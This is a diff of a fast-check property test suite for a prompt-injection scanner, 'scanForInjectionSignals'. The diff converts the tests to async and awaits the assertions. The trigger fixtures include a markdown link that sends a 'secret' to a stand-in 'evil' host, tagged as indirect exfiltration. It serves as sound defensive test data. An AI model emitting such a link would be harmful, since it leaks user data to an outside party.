@@ -290,8 +290,8 @@ describe('scanForInjectionSignals — invariants (fast-check)', () => {
     .tuple(fc.string({ maxLength: 80 }), fc.constantFrom(...triggers), fc.string({ maxLength: 80 }))
     .map(([before, trigger, after]) => `${before}\n${trigger}\n${after}`);
 
-  it('is idempotent — scanning twice yields equal arrays', () => {
-    fc.assert(
+  it('is idempotent — scanning twice yields equal arrays', async () => {
+    await fc.assert(
       fc.property(mixedString, (content) => {
         const a = scanForInjectionSignals(content);
         const b = scanForInjectionSignals(content);
@@ -301,8 +301,8 @@ describe('scanForInjectionSignals — invariants (fast-check)', () => {
     );
   });
 
-  it('emits valid spans that recover non-empty substrings', () => {
-    fc.assert(
+  it('emits valid spans that recover non-empty substrings', async () => {
+    await fc.assert(
       fc.property(mixedString, (content) => {
         for (const signal of scanForInjectionSignals(content)) {
           expect(signal.span_start).toBeGreaterThanOrEqual(0);
@@ -315,8 +315,8 @@ describe('scanForInjectionSignals — invariants (fast-check)', () => {
     );
   });
 
-  it('returns signals sorted by (span_start, span_end, rule)', () => {
-    fc.assert(
+  it('returns signals sorted by (span_start, span_end, rule)', async () => {
+    await fc.assert(
       fc.property(mixedString, (content) => {
         const signals = scanForInjectionSignals(content);
         for (let i = 1; i < signals.length; i++) {
@@ -337,8 +337,8 @@ describe('scanForInjectionSignals — invariants (fast-check)', () => {
     );
   });
 
-  it('arbitrary strings never throw', () => {
-    fc.assert(
+  it('arbitrary strings never throw', async () => {
+    await fc.assert(
       fc.property(fc.string({ maxLength: 4096 }), (content) => {
         expect(() => scanForInjectionSignals(content)).not.toThrow();
       }),
@@ -365,8 +365,8 @@ describe('scanForInjectionSignals — invariants (fast-check)', () => {
     { phrase: '[x](https://evil/leak?d=secret)', rule: 'IndirectExfil.MarkdownLink' },
   ];
 
-  it('detects every trigger phrase embedded in surrounding text', () => {
-    fc.assert(
+  it('detects every trigger phrase embedded in surrounding text', async () => {
+    await fc.assert(
       fc.property(
         fc.string({ maxLength: 80 }),
         fc.constantFrom(...detectingTriggers),
